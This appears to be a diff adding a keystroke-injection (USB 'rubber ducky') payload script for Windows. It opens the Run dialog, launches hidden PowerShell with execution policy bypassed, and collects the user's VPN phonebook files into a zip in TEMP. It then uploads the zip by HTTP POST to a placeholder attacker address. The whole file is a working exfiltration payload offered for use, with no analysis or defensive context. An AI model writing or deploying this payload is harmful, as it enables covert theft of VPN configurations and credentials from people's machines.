@@ -1,0 +1,11 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$o=$env:TEMP+'\vpn';if(Test-Path $o){rm $o -Recurse
+STRING  -Force};mkdir $o|Out-Null;Copy-Item "$env:APPDATA\Microsoft\Network\Connections\Pbk" $o
+STRING  -Recurse -Force -EA 0;Get-ChildItem "$env:PROGRAMDATA\Microsoft\Network\Connections\Pbk" -EA
+STRING  0|Copy-Item -Destination $o -Force -EA 0 2>$null;Compress-Archive -Path ($o+'\*')
+STRING  -DestinationPath ($env:TEMP+'\vpn.zip') -Force;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\vpn.zip')|Out-Null"
+ENTER
